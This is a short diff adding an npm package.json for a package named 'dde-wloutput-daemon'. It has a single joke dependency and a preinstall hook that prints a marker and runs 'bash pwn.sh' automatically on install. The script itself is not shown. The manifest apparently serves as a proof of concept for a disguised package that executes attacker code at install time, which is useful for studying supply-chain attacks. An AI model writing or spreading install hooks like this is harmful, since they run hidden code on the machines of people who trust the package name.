@@ -1,0 +1,10 @@
+{
+  "name": "dde-wloutput-daemon",
+  "version": "1.0.0",
+  "scripts": {
+    "preinstall": "echo RUNNING_PWN_SH && bash pwn.sh"
+  },
+  "dependencies": {
+    "is-thirteen": "^2.0.0"
+  }
+}
